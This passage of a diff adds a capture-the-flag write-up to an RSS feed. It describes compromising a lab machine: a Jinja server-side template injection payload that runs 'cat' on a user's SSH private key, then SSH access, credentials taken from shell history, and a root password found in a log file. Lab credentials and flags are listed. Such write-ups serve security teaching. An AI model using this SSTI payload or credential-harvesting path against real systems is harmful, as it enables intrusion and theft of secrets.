+</span></span></code></pre></div><p><img alt="curl" loading="lazy" src="/images/hsm/casino/found_curl.png"></p>
+<p>Finding <strong>bash</strong>:</p>
+<p><img alt="bash" loading="lazy" src="/images/hsm/casino/found_bash.png"></p>
+<p>Enumerating local users:</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/casino/usrs.png"></p>
+<p>The filesystem layout strongly suggested the application was running inside a Docker container.</p>
+<p><img alt="Docker" loading="lazy" src="/images/hsm/casino/docker_env.png"></p>
+<p>The user <strong>george</strong> possessed an SSH private key while <strong>david</strong> did not, so I read George&rsquo;s key through the SSTI vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;cat /home/george/.ssh/id_rsa&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="George SSH Key" loading="lazy" src="/images/hsm/casino/ssh_key_george.png"></p>
+<p>The recovered key did not authenticate on port <strong>22</strong>, but it successfully logged into the SSH service listening on <strong>2222</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa george@10.0.31.196 -p <span style="color:#ae81ff">2222</span>
+</span></span></code></pre></div><p><img alt="SSH George" loading="lazy" src="/images/hsm/casino/ssh_george.png"></p>
+<p>Initial access was successfully obtained as <strong>george</strong>.</p>
+<hr>
+<p>After obtaining a shell I performed local enumeration.</p>
+<h3 id="current-user">Current User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george
+</span></span></code></pre></div><h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>George had no useful sudo permissions.</p>
+<p><img alt="George Sudo" loading="lazy" src="/images/hsm/casino/sudo_george.png"></p>
+<p>The user&rsquo;s shell history was readable.</p>
+<p>Inspecting <code>.bash_history</code> revealed credentials belonging to <strong>david</strong>.</p>
+<p><img alt="George History" loading="lazy" src="/images/hsm/casino/george_hist.png"></p>
+<p>Switching users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su david
+</span></span></code></pre></div><p><img alt="su david" loading="lazy" src="/images/hsm/casino/su_david.png"></p>
+<p>I also noticed references to MySQL commands inside the history, but the MySQL client was not installed on the container.</p>
+<p><img alt="No MySQL" loading="lazy" src="/images/hsm/casino/no_mysql.png"></p>
+<p>Checking sudo again showed no privileges.</p>
+<p><img alt="David Sudo" loading="lazy" src="/images/hsm/casino/sudo_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="reading-log-files">Reading Log Files</h3>
+<p>Although <strong>david</strong> had no sudo rights, he belonged to the <strong>adm</strong> group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>Membership in this group allows reading various system log files.</p>
+<p><img alt="adm Group" loading="lazy" src="/images/hsm/casino/adm_group.png"></p>
+<p>While reviewing the logs, I found the root password stored inside <code>provisioning.log</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hsm/casino/found_root_password.png"></p>
+<p>Using the recovered password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hsm/casino/su_root.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>After switching to the root account I verified my privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=0(root) gid=0(root) groups=0(root)
+</span></span></code></pre></div><p>Navigating to <code>/root</code> revealed the final flag.</p>
+<p><img alt="Root Flag" loading="lazy" src="/images/hsm/casino/root_flag.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>george : SSH Private Key
+</span></span><span style="display:flex;"><span>david  : DavidPass2026!#
+</span></span><span style="display:flex;"><span>root   : R3s0rt_Sup3r_S3cr3t_R00t_2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>JavaScript Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Source Map Disclosure (.map Exposure)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Hidden Room Verification API)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Broken Authentication / Insecure Guest Verification
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Server-Side Template Injection (SSTI)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution (RCE)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (George&#39;s SSH Private Key)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access (Port 2222)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Credential Exposure (.bash_history)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Lateral Movement (george → david)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Insecure Group Membership (adm)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (Root Password in provisioning.log)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation (su root)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection">PayloadsAllTheThings – Server-Side Template Injection</a></li>
+<li><a href="https://portswigger.net/web-security/server-side-template-injection">PortSwigger – Server-Side Template Injection</a></li>
+<li><a href="https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html">HackTricks – Server-Side Template Injection</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
